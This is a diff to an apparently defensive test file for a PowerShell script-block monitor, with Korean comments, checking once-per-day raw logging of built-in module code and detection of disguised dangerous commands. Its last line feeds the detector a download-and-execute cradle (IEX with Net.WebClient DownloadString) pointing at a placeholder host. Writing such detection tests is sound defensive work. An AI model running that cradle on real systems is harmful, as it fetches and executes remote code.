@@ -22,7 +22,9 @@ def test_builtin_module_code_is_not_suspicious(tmp_path):
     e, h = _hub(tmp_path)
     w = h.win
     for i in range(1, 7):
-        assert w.handle(_ps(HEAD if i == 1 else "$x = 1 } else {", "b1", i, 6)) is not None      # 원문 로그는 남김
+        r = w.handle(_ps(HEAD if i == 1 else "$x = 1 } else {", "b1", i, 6))
+        assert (r is not None) == (i == 1)                    # 원문은 모듈마다 하루 한 번만
+    assert w.handle(_ps(HEAD, "b1-again")) is None
     assert _detail(h)["ps"] == [] and not [x for x in e.events if x.attrs.get("win_synthetic")]
     # 자동 생성 코드로 위장해도 위험 명령이 있으면 잡음(앞·뒤 조각 모두)
     w.handle(_ps(HEAD + "\nIEX (New-Object Net.WebClient).DownloadString('http://x')", "b2"))
